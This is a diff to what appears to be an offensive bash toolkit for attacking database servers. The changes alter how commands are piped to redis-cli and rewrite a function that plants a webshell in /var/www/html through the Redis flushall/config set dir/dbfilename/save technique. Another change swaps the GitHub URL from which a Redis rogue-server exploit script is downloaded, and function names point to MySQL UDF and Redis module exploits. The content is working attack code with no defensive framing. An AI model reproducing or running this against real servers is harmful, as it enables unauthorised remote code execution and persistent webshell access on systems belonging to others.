@@ -300,7 +300,7 @@ run_redis_cli() {
     fi
     if [[ ! -z $redis_command ]]; then
         echo "Executing Redis command: $redis_command"
-        redis-cli -h $target_ip -p $target_port $password_option $redis_command | tee >(remove_color_to_log "$log_dir/redis_$target_ip.log")
+        printf "%s\n" "$redis_command" |redis-cli -h $target_ip -p $target_port $password_option | tee >(remove_color_to_log "$log_dir/redis_$target_ip.log")
         return 0
     fi
     if [[ ! -z $cmd ]] && [[ ! -z $redis_version ]]; then
@@ -350,11 +350,13 @@ perform_redis_webshell_upload() {
     if [[ -z $output_path ]]; then
         output_path="/var/www/html"
     fi
-    echo 'flushall'
-    echo "set shell '$webshell'"
-    echo "config set dbfilename shell.$webshell_type"
-    echo "config set dir $output_path"
-    echo "save"
+    output_cmd="flushall"$'\n'
+    output_cmd+="set shell '$webshell'"$'\n'
+    output_cmd+="config set dbfilename shell.$webshell_type"$'\n'
+    output_cmd+="config set dir $output_path"$'\n'
+    output_cmd+="save"$'\n'
+    echo "$output_cmd"
+
 }
 
 perform_redis_module_exploit() {
@@ -439,7 +441,7 @@ perform_mysql_udf_exploit() {
 
 perform_redis_sync_exploit() {
     local cve_dir="redis_sync_exploit"
-    local url="https://raw.githubusercontent.com/LoRexxar/redis-rogue-server/refs/heads/master/redis-rogue-server.py"
+    local url="https://raw.githubusercontent.com/n0b0dyCN/redis-rogue-server/refs/heads/master/redis-rogue-server.py"
     if [[ ! -d $cve_dir ]]; then
         mkdir -p "$cve_dir"
     fi
